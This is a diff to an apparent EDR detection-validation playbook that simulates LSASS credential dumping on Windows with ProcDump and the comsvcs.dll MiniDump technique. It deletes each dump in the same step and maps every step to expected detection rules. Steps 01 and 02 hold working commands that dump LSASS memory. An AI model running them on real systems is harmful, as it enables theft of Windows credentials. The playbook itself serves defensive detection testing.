@@ -39,12 +39,25 @@ validated against dataset=xdr_data.
 `id: step-01` · identity `administrator` · [`T1003.001`](https://attack.mitre.org/techniques/T1003/001/) · platforms `windows`
 
 ```bash
-Invoke-AtomicTest T1003.001 -TestNumbers 1 -GetPrereqs; Invoke-AtomicTest T1003.001 -TestNumbers 1
+$pd = @(Get-Command procdump64.exe, procdump.exe -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Source) + @('C:\AtomicRedTeam\ExternalPayloads\procdump.exe') | Where-Object { $_ -and (Test-Path -LiteralPath $_) } | Select-Object -First 1
+if (-not $pd) { Write-Error 'ProcDump not found on PATH or at C:\AtomicRedTeam\ExternalPayloads\procdump.exe: step-01 did not run, which is not a detection miss'; exit 1 }
+# comsvcs/ProcDump argument parsing breaks on a path with spaces, so a
+# spaced %TEMP% falls back to the system Temp directory.
+$dir = if ($env:TEMP -match '\s') { Join-Path $env:SystemRoot 'Temp' } else { $env:TEMP }
+$dmp = Join-Path $dir 'lsass-cortexsim-procdump.dmp'
+Remove-Item -Force -ErrorAction SilentlyContinue -LiteralPath $dmp
+& $pd -accepteula -ma lsass.exe $dmp
+if (-not (Test-Path -LiteralPath $dmp)) { Write-Error ('ProcDump wrote no dump (exit code {0}). This step cannot tell why: an endpoint-agent block, a beacon that is not elevated and LSASS running as a protected process look the same from here, so read the agent''s prevention log before scoring it' -f $LASTEXITCODE); exit 1 }
+$len = (Get-Item -LiteralPath $dmp).Length
+Remove-Item -Force -LiteralPath $dmp
+# ProcDump's exit code is a dump count, not a status.
+$global:LASTEXITCODE = 0
+Write-Output "cortexsim-edr006-procdump-lsass-dump-written bytes=$len (deleted in-step)"
 ```
 
 | Expected detection | Plane | Type | Card |
 |---|---|---|---|
-| Non-allowlisted process opens a handle to lsass.exe requesting PROCESS_VM_READ / PROCESS_QUERY_INFORMATION | `EDR` | `BIOC` | `TTP-2026-0002`<br/>`bioc-lsass-handle-open-with-sensitive-access-rights` |
+| ProcDump (-ma), a non-allowlisted process, opens lsass.exe with an access mask that includes PROCESS_VM_READ (0x10) or PROCESS_QUERY_INFORMATION (0x400) | `EDR` | `BIOC` | `TTP-2026-0002`<br/>`bioc-lsass-handle-open-with-sensitive-access-rights` |
 | Confirm LSASS access originating from a process outside the AV/EDR allowlist | `EDR` | `XQL` | `TTP-2026-0002`<br/>`xql-confirm-lsass-access-from-non-allowlisted-process` |
 
 ### 2. Dump LSASS via comsvcs.dll MiniDump LOLBin (lives-off-the-land)
@@ -52,7 +65,25 @@ Invoke-AtomicTest T1003.001 -TestNumbers 1 -GetPrereqs; Invoke-AtomicTest T1003.
 `id: step-02` · identity `administrator` · [`T1218.011`](https://attack.mitre.org/techniques/T1218/011/) · platforms `windows` · descends from `step-01` via `shared_entity`
 
 ```bash
-Invoke-AtomicTest T1003.001 -TestNumbers 3
+$dir = if ($env:TEMP -match '\s') { Join-Path $env:SystemRoot 'Temp' } else { $env:TEMP }
+$dmp = Join-Path $dir 'lsass-cortexsim.dmp'
+Remove-Item -Force -ErrorAction SilentlyContinue -LiteralPath $dmp
+$lsass = (Get-Process -Name lsass).Id
+$rd = Start-Process -FilePath "$env:SystemRoot\System32\rundll32.exe" -ArgumentList ('{0}\System32\comsvcs.dll, MiniDump {1} {2} full' -f $env:SystemRoot, $lsass, $dmp) -NoNewWindow -Wait -PassThru
+$len = -1
+for ($i = 0; $i -lt 30; $i++) {
+  if (Test-Path -LiteralPath $dmp) {
+    $now = (Get-Item -LiteralPath $dmp).Length
+    if ($now -gt 0 -and $now -eq $len) { break }
+    $len = $now
+  } elseif ($i -ge 4) { break }
+  Start-Sleep -Milliseconds 500
+}
+Remove-Item -Force -ErrorAction SilentlyContinue -LiteralPath $dmp
+if (Test-Path -LiteralPath $dmp) { Write-Error "could not delete $dmp, which holds LSASS memory: remove it by hand"; exit 1 }
+if ($len -le 0) { Write-Error ('comsvcs MiniDump left no dump after rundll32 exited (exit code {0}). This step cannot tell why: an endpoint-agent block, a beacon that is not elevated and LSASS running as a protected process look the same from here, so read the agent''s prevention log before scoring it' -f $rd.ExitCode); exit 1 }
+$global:LASTEXITCODE = 0
+Write-Output "cortexsim-edr006-comsvcs-minidump-written bytes=$len (deleted in-step)"
 ```
 
 | Expected detection | Plane | Type | Card |
@@ -66,7 +97,10 @@ Invoke-AtomicTest T1003.001 -TestNumbers 3
 `id: step-03` · identity `administrator` · [`T1003.001`](https://attack.mitre.org/techniques/T1003/001/) · platforms `windows` · descends from `step-02` via `shared_entity`
 
 ```bash
-Get-ChildItem "$env:TEMP\lsass-*.dmp" -ErrorAction SilentlyContinue | Select-Object FullName, Length; Write-Host '[*] LSASS dump sequence complete — validating XSIAM correlation'
+$left = @(Get-ChildItem -Force -ErrorAction SilentlyContinue -Path "$env:TEMP\lsass-cortexsim*.dmp", "$env:SystemRoot\Temp\lsass-cortexsim*.dmp")
+if ($left.Count -gt 0) { $left | Select-Object FullName, Length; Write-Error 'an LSASS dump from steps 01-02 is still on disk'; exit 1 }
+Write-Output 'cortexsim-edr006-no-lsass-dump-left-on-disk'
+Write-Output '[*] LSASS dump sequence complete — validating XSIAM correlation'
 ```
 
 | Expected detection | Plane | Type | Card |
@@ -82,8 +116,8 @@ Get-ChildItem "$env:TEMP\lsass-*.dmp" -ErrorAction SilentlyContinue | Select-Obj
 ## Cleanup
 
 ```bash
-Remove-Item "$env:TEMP\lsass-*.dmp" -Force -ErrorAction SilentlyContinue
-Write-Host '[CortexSim] SIM-EDR-006 cleanup complete — dump artifacts removed'
+$found = @(Get-ChildItem -Force -ErrorAction SilentlyContinue -Path "$env:TEMP\lsass-cortexsim*.dmp", "$env:SystemRoot\Temp\lsass-cortexsim*.dmp", "$env:TEMP\lsass-comsvcs.dmp", "$env:SystemRoot\Temp\lsass_dump.dmp", "$env:SystemRoot\Temp\dumpert.dmp"); foreach ($f in $found) { Remove-Item -Force -LiteralPath $f.FullName; Write-Output ('removed ' + $f.FullName + ' (' + $f.Length + ' bytes)') }; if ($found.Count -eq 0) { Write-Output 'no LSASS dump artifacts were on disk' }
+Write-Host '[CortexSim] SIM-EDR-006 cleanup complete'
 ```
 
 ---
